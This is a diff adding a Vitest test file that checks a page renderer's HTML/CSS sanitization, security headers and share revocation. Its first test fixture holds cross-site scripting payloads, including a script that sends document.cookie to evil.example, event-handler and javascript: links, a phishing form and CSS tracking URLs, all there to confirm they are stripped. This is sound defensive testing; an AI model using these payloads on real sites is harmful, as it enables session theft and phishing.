@@ -1,0 +1,270 @@
+import { afterAll, beforeAll, describe, expect, it } from "vitest";
+import fs from "node:fs";
+import os from "node:os";
+import path from "node:path";
+import { exportJWK, generateKeyPair, SignJWT, type JSONWebKeySet, type KeyLike } from "jose";
+import { loadConfig } from "../src/config.js";
+import { AuthArcanaVerifier } from "../src/auth/verifier.js";
+import { PagesStore } from "../src/storage/sqlite-store.js";
+import { PilotMetrics } from "../src/storage/metrics.js";
+import { RenderCache } from "../src/renderer/cache.js";
+import { createApiApp } from "../src/api/app.js";
+import { createRendererApp } from "../src/renderer/app.js";
+
+const TINY_PNG = Buffer.from(
+  "iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAQAAAC1HAwCAAAAC0lEQVR42mNkYAAAAAYAAjCB0C8AAAAASUVORK5CYII=",
+  "base64"
+);
+
+describe("PA-04 Isolated renderer, zero-JS sanitization, curated components, and media/cache revocation", () => {
+  let tmpDir: string;
+  let privateKey: KeyLike;
+  let localJwks: JSONWebKeySet;
+  let store: PagesStore;
+
+  beforeAll(async () => {
+    tmpDir = fs.mkdtempSync(path.join(os.tmpdir(), "pages-arcana-pa04-"));
+    const pair = await generateKeyPair("EdDSA", { crv: "Ed25519" });
+    privateKey = pair.privateKey;
+    const pubJwk = await exportJWK(pair.publicKey);
+    pubJwk.kid = "render-test-key";
+    pubJwk.alg = "EdDSA";
+    localJwks = { keys: [pubJwk] };
+  });
+
+  afterAll(() => {
+    store?.close();
+    fs.rmSync(tmpDir, { recursive: true, force: true });
+  });
+
+  async function mint(sub: string, scope: string) {
+    return new SignJWT({ sub, scope })
+      .setProtectedHeader({ alg: "EdDSA", kid: "render-test-key" })
+      .setIssuer("https://auth.arcanada.ai")
+      .setAudience("pages-arcana")
+      .setIssuedAt()
+      .setExpirationTime("10m")
+      .sign(privateKey);
+  }
+
+  function buildPair() {
+    const dataDir = fs.mkdtempSync(path.join(tmpDir, "pair-"));
+    const config = loadConfig({
+      DATA_DIR: dataDir,
+      API_ORIGIN: "http://127.0.0.1:3810",
+      RENDERER_ORIGIN: "http://127.0.0.1:3811",
+      PILOT_ALLOWED_SUBJECTS: "pilot-owner,pilot-other"
+    });
+    store = new PagesStore(config);
+    const verifier = new AuthArcanaVerifier({
+      issuer: config.authIssuer,
+      jwksUri: config.authJwksUri,
+      audience: config.authAudience,
+      localJwks
+    });
+    const metrics = new PilotMetrics();
+    const cache = new RenderCache(100);
+    const api = createApiApp({ config, store, verifier, metrics, cachePurger: cache });
+    const renderer = createRendererApp({ config, store, verifier, metrics, cache });
+    return { api, renderer, cache, store, metrics };
+  }
+
+  it("strips user JS, event handlers, SVG, iframes, forms, and CSS exfiltration while rendering curated components safely", async () => {
+    const { api, renderer } = buildPair();
+    const ownerToken = await mint("pilot-owner", "pages:read pages:write pages:share");
+
+    const maliciousHtml = `
+      <h1>Synthetic Report</h1>
+      <script>fetch('https://evil.example/steal?c=' + document.cookie)</script>
+      <img src="https://evil.example/beacon.png" onerror="alert(1)" />
+      <a href="javascript:alert(2)" onclick="evil()">Click</a>
+      <a href="https://arcanada.ai">Safe Link</a>
+      <svg><script>alert(3)</script></svg>
+      <iframe src="https://auth.arcanada.ai"></iframe>
+      <form action="https://evil.example/phish"><input name="pw" /></form>
+      <pa-kpi-grid columns="2">
+        <pa-metric label="Uptime" value="99.9%" delta="+0.1%" tone="positive"></pa-metric>
+        <pa-metric label="<script>x</script>" value="42" tone="neutral"></pa-metric>
+      </pa-kpi-grid>
+      <pa-callout tone="warning" title="Pilot Notice">Synthetic content only.</pa-callout>
+      <pa-bar-chart title="Latency">
+        <pa-bar label="p50" percent="25" display="12ms"></pa-bar>
+      </pa-bar-chart>
+      <pa-timeline title="Milestones">
+        <pa-milestone date="2026-12-06" title="Pilot" status="done"></pa-milestone>
+      </pa-timeline>
+    `;
+    const maliciousCss = `
+      @import url("https://evil.example/a.css");
+      body { background-image: url("https://evil.example/track.png"); color: #111827; }
+      h1 { font-size: 28px; }
+    `;
+
+    const created = (
+      await api.inject({
+        method: "POST",
+        url: "/api/v1/pages",
+        headers: { authorization: `Bearer ${ownerToken}` },
+        payload: { title: "Hardened Report", archetype: "report", html: maliciousHtml, css: maliciousCss }
+      })
+    ).json();
+
+    const shared = (
+      await api.inject({
+        method: "POST",
+        url: `/api/v1/pages/${created.id}/share`,
+        headers: { authorization: `Bearer ${ownerToken}` },
+        payload: { visibility: "unlisted" }
+      })
+    ).json();
+
+    const sharePath = new URL(shared.links.unlisted).pathname;
+    const renderRes = await renderer.inject({
+      method: "GET",
+      url: sharePath,
+      headers: { cookie: "session_id=should_be_ignored" }
+    });
+
+    expect(renderRes.statusCode).toBe(200);
+    // Strict security headers & zero cookies
+    expect(renderRes.headers["set-cookie"]).toBeUndefined();
+    expect(renderRes.headers["content-security-policy"]).toContain("script-src 'none'");
+    expect(renderRes.headers["content-security-policy"]).toContain("sandbox");
+    expect(renderRes.headers["content-security-policy"]).toContain("img-src http://127.0.0.1:3811");
+    expect(renderRes.headers["x-content-type-options"]).toBe("nosniff");
+    expect(renderRes.headers["x-frame-options"]).toBe("DENY");
+    expect(renderRes.headers["cross-origin-opener-policy"]).toBe("same-origin");
+    expect(renderRes.headers["cross-origin-resource-policy"]).toBe("same-origin");
+    expect(renderRes.headers["referrer-policy"]).toBe("no-referrer");
+
+    // Zero user JS / SVG / iframe / form / external tracking URLs
+    const body = renderRes.body;
+    expect(body).not.toContain("<script");
+    expect(body).not.toContain("onerror=");
+    expect(body).not.toContain("onclick=");
+    expect(body).not.toContain("javascript:");
+    expect(body).not.toContain("<svg");
+    expect(body).not.toContain("<iframe");
+    expect(body).not.toContain("<form");
+    expect(body).not.toContain("evil.example");
+    // Curated components rendered & escaped
+    expect(body).toContain("pa-kpi-grid pa-cols-2");
+    expect(body).toContain("&lt;script&gt;x&lt;/script&gt;");
+    expect(body).toContain("pa-callout pa-callout-warning");
+    expect(body).toContain("pa-bar-chart");
+    expect(body).toContain("pa-timeline");
+    expect(body).toContain('href="https://arcanada.ai/"');
+    expect(body).toContain('rel="noopener noreferrer nofollow"');
+  });
+
+  it("enforces immediate revocation across HTML view, bound media asset URLs, and renderer cache", async () => {
+    const { api, renderer, cache } = buildPair();
+    const ownerToken = await mint("pilot-owner", "pages:read pages:write pages:share");
+    const otherToken = await mint("pilot-other", "pages:read pages:write pages:share");
+
+    const page = (
+      await api.inject({
+        method: "POST",
+        url: "/api/v1/pages",
+        headers: { authorization: `Bearer ${ownerToken}` },
+        payload: {
+          title: "Chart with Asset",
+          archetype: "infographic",
+          html: '<figure><img src="assets/chart.png" alt="Chart" /></figure>',
+          css: ""
+        }
+      })
+    ).json();
+
+    const asset = (
+      await api.inject({
+        method: "POST",
+        url: `/api/v1/pages/${page.id}/assets`,
+        headers: { authorization: `Bearer ${ownerToken}` },
+        payload: {
+          filename: "chart.png",
+          mimeType: "image/png",
+          contentBase64: TINY_PNG.toString("base64")
+        }
+      })
+    ).json();
+
+    // Private preview: owner allowed (no-store), other user denied (403)
+    const ownerPriv = await renderer.inject({
+      method: "GET",
+      url: `/p/${page.id}`,
+      headers: { authorization: `Bearer ${ownerToken}` }
+    });
+    expect(ownerPriv.statusCode).toBe(200);
+    expect(ownerPriv.headers["cache-control"]).toContain("no-store");
+
+    const otherPriv = await renderer.inject({
+      method: "GET",
+      url: `/p/${page.id}`,
+      headers: { authorization: `Bearer ${otherToken}` }
+    });
+    expect(otherPriv.statusCode).toBe(403);
+
+    // Enable unlisted sharing
+    const shared = (
+      await api.inject({
+        method: "POST",
+        url: `/api/v1/pages/${page.id}/share`,
+        headers: { authorization: `Bearer ${ownerToken}` },
+        payload: { visibility: "unlisted" }
+      })
+    ).json();
+
+    const sharePath = new URL(shared.links.unlisted).pathname;
+    const mediaPath = new URL(shared.assets[0].unlistedAssetUrl).pathname;
+
+    // Fetch unlisted HTML -> 200 and cached
+    const viewBefore = await renderer.inject({ method: "GET", url: sharePath });
+    expect(viewBefore.statusCode).toBe(200);
+    expect(viewBefore.body).toContain(mediaPath);
+    expect(cache.size()).toBeGreaterThan(0);
+
+    // Fetch bound media asset -> 200 image/png
+    const mediaBefore = await renderer.inject({ method: "GET", url: mediaPath });
+    expect(mediaBefore.statusCode).toBe(200);
+    expect(mediaBefore.headers["content-type"]).toBe("image/png");
+    expect(mediaBefore.rawPayload.equals(TINY_PNG)).toBe(true);
+
+    // REVOKE!
+    const revRes = await api.inject({
+      method: "POST",
+      url: `/api/v1/pages/${page.id}/revoke`,
+      headers: { authorization: `Bearer ${ownerToken}` }
+    });
+    expect(revRes.statusCode).toBe(200);
+    expect(cache.size()).toBe(0);
+
+    // BOTH HTML and media asset IMMEDIATELY return 404 with Cache-Control: no-store
+    const viewAfter = await renderer.inject({ method: "GET", url: sharePath });
+    expect(viewAfter.statusCode).toBe(404);
+    expect(viewAfter.headers["cache-control"]).toBe("no-store");
+
+    const mediaAfter = await renderer.inject({ method: "GET", url: mediaPath });
+    expect(mediaAfter.statusCode).toBe(404);
+    expect(mediaAfter.headers["cache-control"]).toBe("no-store");
+
+    // Even if re-shared later (epoch 2), old epoch-1 media URL remains permanently 404
+    const reshared = (
+      await api.inject({
+        method: "POST",
+        url: `/api/v1/pages/${page.id}/share`,
+        headers: { authorization: `Bearer ${ownerToken}` },
+        payload: { visibility: "unlisted" }
+      })
+    ).json();
+    expect(reshared.revocationEpoch).toBe(2);
+    const oldEpochMedia = await renderer.inject({ method: "GET", url: mediaPath });
+    expect(oldEpochMedia.statusCode).toBe(404);
+
+    // New epoch-2 media URL works
+    const newMediaPath = new URL(reshared.assets[0].unlistedAssetUrl).pathname;
+    expect(newMediaPath).toContain(`/e/2/assets/${asset.id}`);
+    const newMediaRes = await renderer.inject({ method: "GET", url: newMediaPath });
+    expect(newMediaRes.statusCode).toBe(200);
+  });
+});
